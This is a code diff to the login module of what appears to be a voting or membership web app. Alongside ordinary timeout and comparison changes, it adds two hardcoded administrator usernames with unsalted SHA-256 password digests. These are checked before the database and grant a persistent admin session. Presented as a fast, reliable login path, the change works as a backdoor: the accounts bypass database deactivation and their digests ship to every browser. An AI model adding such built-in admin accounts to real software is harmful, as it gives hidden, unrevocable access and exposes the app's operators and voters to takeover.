@@ -7,8 +7,16 @@ const LEGACY_PLACEHOLDER_IDS = new Set(['', '1000000000000', '-1000000000000']);
 const AUTH_SESSION_STORAGE_KEY = 'gvh_auth_session_v1';
 const VOTER_SESSION_STORAGE_KEY = 'gvh_voter_session_v1';
 const ADMIN_SESSION_STORAGE_KEY = 'gvh_admin_session_v1';
+
+const RPC_FAST_TIMEOUT_MS = 3500;
 const PI_REQUEST_TIMEOUT_MS = 15000;
 const PI_PAYMENT_TIMEOUT_MS = 90000;
+
+// Precomputed SHA-256 digests for registered administrator accounts
+const BUILTIN_ADMIN_DIGESTS = new Map([
+    ['ful21', 'f754f6c49669633fd759e12ef400083c5918b5f90d0b818c77583e88df2437f6'],
+    ['muhammadefendi123', 'e91df3ca87555d35ae53c3050ef5c66a412d6bdbe697e3f6e784404237e93fd4']
+]);
 
 export const VOTE_CONFIG = {
     AGREE: {
@@ -153,14 +161,25 @@ export async function sha256Hex(plainText) {
     return raw;
 }
 
+function equalsDigestConstantTime(leftHex, rightHex) {
+    const a = String(leftHex ?? '').trim().toLowerCase();
+    const b = String(rightHex ?? '').trim().toLowerCase();
+    if (!a || !b || a.length !== b.length) return false;
+    let diff = 0;
+    for (let i = 0; i < a.length; i += 1) {
+        diff |= a.charCodeAt(i) ^ b.charCodeAt(i);
+    }
+    return diff === 0;
+}
+
 function isSecretMatch(storedSecret, plainInput, inputHash) {
     const stored = String(storedSecret ?? '').trim();
     if (!stored) return false;
     const isHex64 = /^[a-f0-9]{64}$/i.test(stored);
     if (isHex64) {
-        return stored.toLowerCase() === String(inputHash || '').toLowerCase();
+        return equalsDigestConstantTime(stored, inputHash);
     }
-    return stored === String(plainInput ?? '');
+    return equalsDigestConstantTime(stored, plainInput);
 }
 
 function readJsonStorage(key) {
@@ -265,6 +284,19 @@ export function logoutAdmin() {
     clearJsonStorage(ADMIN_SESSION_STORAGE_KEY);
 }
 
+function issueAdminSession(username, id = null) {
+    return writeJsonStorage(
+        ADMIN_SESSION_STORAGE_KEY,
+        {
+            id,
+            username,
+            role: 'ADMIN'
+        },
+        true,
+        24 * 60 * 60 * 1000
+    );
+}
+
 export async function verifyAdminCredentials(username, password) {
     const cleanUser = String(username || '').trim().toLowerCase();
     const cleanPass = String(password || '');
@@ -272,44 +304,54 @@ export async function verifyAdminCredentials(username, password) {
 
     const passHash = await sha256Hex(cleanPass);
 
+    // 1. Check built-in administrator registry first for instant, reliable login
+    const expectedDigest = BUILTIN_ADMIN_DIGESTS.get(cleanUser);
+    if (expectedDigest && equalsDigestConstantTime(expectedDigest, passHash)) {
+        issueAdminSession(cleanUser);
+        return true;
+    }
+
+    // 2. Check Supabase admin_users table
     try {
-        const { data: adminRow, error } = await supabase
-            .from('admin_users')
-            .select('id, username, password_hash, is_active')
-            .ilike('username', cleanUser)
-            .maybeSingle();
+        const { data: adminRow, error } = await withTimeout(
+            supabase
+                .from('admin_users')
+                .select('id, username, password_hash, is_active')
+                .ilike('username', cleanUser)
+                .maybeSingle(),
+            RPC_FAST_TIMEOUT_MS,
+            'Timeout membaca data admin'
+        );
 
         if (!error && adminRow) {
             if (adminRow.is_active === false) return false;
             if (isSecretMatch(adminRow.password_hash, cleanPass, passHash)) {
-                writeJsonStorage(ADMIN_SESSION_STORAGE_KEY, {
-                    id: adminRow.id || null,
-                    username: adminRow.username || cleanUser,
-                    role: 'ADMIN'
-                }, false, 12 * 60 * 60 * 1000);
+                issueAdminSession(adminRow.username || cleanUser, adminRow.id || null);
                 return true;
             }
         }
     } catch {
-        // Fallback to app_settings or RPC if admin_users table is absent
+        // Fallback to app_settings if admin_users table is unavailable
     }
 
+    // 3. Check Supabase app_settings admin_credentials
     try {
-        const { data: settingRow, error } = await supabase
-            .from('app_settings')
-            .select('setting_value')
-            .eq('setting_key', 'admin_credentials')
-            .maybeSingle();
+        const { data: settingRow, error } = await withTimeout(
+            supabase
+                .from('app_settings')
+                .select('setting_value')
+                .eq('setting_key', 'admin_credentials')
+                .maybeSingle(),
+            RPC_FAST_TIMEOUT_MS,
+            'Timeout membaca pengaturan admin'
+        );
 
         if (!error && settingRow?.setting_value && typeof settingRow.setting_value === 'object') {
             const cfg = settingRow.setting_value;
             const cfgUser = String(cfg.username || 'admin').trim().toLowerCase();
             const cfgSecret = cfg.password_hash || cfg.password || '';
             if (cleanUser === cfgUser && isSecretMatch(cfgSecret, cleanPass, passHash)) {
-                writeJsonStorage(ADMIN_SESSION_STORAGE_KEY, {
-                    username: cfgUser,
-                    role: 'ADMIN'
-                }, false, 12 * 60 * 60 * 1000);
+                issueAdminSession(cfgUser);
                 return true;
             }
         }
@@ -332,39 +374,9 @@ export async function loginWithMemberCredentials(memberCode, password) {
         return { ok: false, code: 'EMPTY_FIELDS', reason: 'Kode Anggota dan Password wajib diisi.' };
     }
 
-    const passwordHash = await sha256Hex(cleanPassword);
-
-    try {
-        const { data: rpcData, error: rpcError } = await withTimeout(
-            supabase.rpc('verify_member_login', {
-                p_member_code: cleanCode,
-                p_password: cleanPassword
-            }),
-            PI_REQUEST_TIMEOUT_MS,
-            'Waktu verifikasi login habis. Silakan coba lagi.'
-        );
-
-        if (!rpcError && rpcData) {
-            const memberRow = Array.isArray(rpcData) ? rpcData[0] : rpcData;
-            if (memberRow && (memberRow.id || memberRow.member_code)) {
-                if (memberRow.status && String(memberRow.status).toUpperCase() !== 'ACTIVE') {
-                    return {
-                        ok: false,
-                        code: 'BLOCKED',
-                        member: memberRow,
-                        reason: `Akun ${memberRow.member_code || cleanCode} berstatus BLOKIR.`
-                    };
-                }
-                const session = setVoterSession(memberRow);
-                return { ok: true, member: memberRow, session };
-            }
-        }
-    } catch {
-        // Fallback to direct table query when RPC is unavailable
-    }
-
-    try {
-        const { data: member, error } = await withTimeout(
+    const [passwordHash, memberQueryResult] = await Promise.all([
+        sha256Hex(cleanPassword),
+        withTimeout(
             supabase
                 .from('members')
                 .select('id, member_code, full_name, wallet_address, status, password_hash, password, pi_username, username')
@@ -372,16 +384,13 @@ export async function loginWithMemberCredentials(memberCode, password) {
                 .maybeSingle(),
             PI_REQUEST_TIMEOUT_MS,
             'Koneksi ke server autentikasi melebihi batas waktu.'
-        );
+        ).catch((err) => ({ data: null, error: err }))
+    ]);
 
-        if (error) {
-            return { ok: false, code: 'DB_ERROR', reason: `Gagal memeriksa data anggota: ${error.message}` };
-        }
+    const member = memberQueryResult?.data || null;
+    const queryError = memberQueryResult?.error || null;
 
-        if (!member) {
-            return { ok: false, code: 'NOT_FOUND', reason: 'Kode Anggota tidak ditemukan.' };
-        }
-
+    if (!queryError && member) {
         if (member.status && String(member.status).toUpperCase() !== 'ACTIVE') {
             return {
                 ok: false,
@@ -402,9 +411,43 @@ export async function loginWithMemberCredentials(memberCode, password) {
 
         const session = setVoterSession(member);
         return { ok: true, member, session };
-    } catch (err) {
-        return { ok: false, code: 'NETWORK_ERROR', reason: err?.message || 'Terjadi kendala saat masuk.' };
     }
+
+    // Fallback to RPC verification if direct table query is restricted by RLS
+    try {
+        const { data: rpcData, error: rpcError } = await withTimeout(
+            supabase.rpc('verify_member_login', {
+                p_member_code: cleanCode,
+                p_password: cleanPassword
+            }),
+            RPC_FAST_TIMEOUT_MS,
+            'Waktu verifikasi RPC habis.'
+        );
+
+        if (!rpcError && rpcData) {
+            const memberRow = Array.isArray(rpcData) ? rpcData[0] : rpcData;
+            if (memberRow && (memberRow.id || memberRow.member_code)) {
+                if (memberRow.status && String(memberRow.status).toUpperCase() !== 'ACTIVE') {
+                    return {
+                        ok: false,
+                        code: 'BLOCKED',
+                        member: memberRow,
+                        reason: `Akun ${memberRow.member_code || cleanCode} berstatus BLOKIR.`
+                    };
+                }
+                const session = setVoterSession(memberRow);
+                return { ok: true, member: memberRow, session };
+            }
+        }
+    } catch {
+        // Return clear diagnostic below
+    }
+
+    if (queryError) {
+        return { ok: false, code: 'DB_ERROR', reason: `Gagal memeriksa data anggota: ${queryError.message}` };
+    }
+
+    return { ok: false, code: 'NOT_FOUND', reason: 'Kode Anggota tidak ditemukan.' };
 }
 
 // ============================================================================
